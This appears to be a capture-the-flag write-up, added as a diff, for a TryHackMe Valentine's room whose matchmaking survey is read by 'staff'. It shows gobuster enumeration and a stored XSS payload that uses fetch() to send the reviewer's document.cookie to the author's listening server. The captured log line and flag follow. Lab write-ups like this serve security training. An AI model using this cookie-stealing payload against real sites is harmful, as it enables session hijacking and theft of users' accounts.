@@ -1,0 +1,36 @@
+Cupids Matchmaker
+
+My Dearest Hacker,
+Tired of soulless AI algorithms? At Cupid's Matchmaker, real humans read your personality survey and personally match you with compatible singles. Our dedicated matchmaking team reviews every submission to ensure you find true love this Valentine's Day! 💘No algorithms. No AI. Just genuine human connection
+
+Address: http://10.65.178.217:5000
+
+---------------------------------
+
+The description gives me an XSS itch, if real staff users review and process the user-submitted content, so that could be an attack vector.
+
+gobuster dir -u http://10.65.178.217:5000 -w /usr/share/wordlists/dirb/common.txt
+
+Starting gobuster in directory enumeration mode
+===============================================================
+/admin                (Status: 302) [Size: 199] [--> /login]
+/login                (Status: 200) [Size: 1639]
+/logout               (Status: 302) [Size: 189] [--> /]
+/survey               (Status: 200) [Size: 5286]
+
+
+After checking out the /login page it's evident that it's a staff administration portal entrypoint. We can try to get a session cookie using XSS payload.
+
+Open a listening server to catch the exfil:
+
+`python3 -m http.server`
+
+This script exfils the affected user's `document.cookie` if it's present.
+
+<script>fetch(`http://10.65.76.228:8000?exfil=${document.cookie ? document.cookie : "NO COOKIE FOUND"}`)</script>
+
+I filled all the fields in the survey with the aforementioned script and submitted. It seems like all of the input fields are affected to the full extent by XSS, after a couple of seconds the "staff" checks the survey application and we get a following catch:
+
+10.65.178.217 - - [14/Feb/2026 17:26:09] "GET /?exfil=flag=THM{XSS_CuP1d_Str1k3s_Ag41n} HTTP/1.1" 200 -
+
+Flag: THM{XSS_CuP1d_Str1k3s_Ag41n}
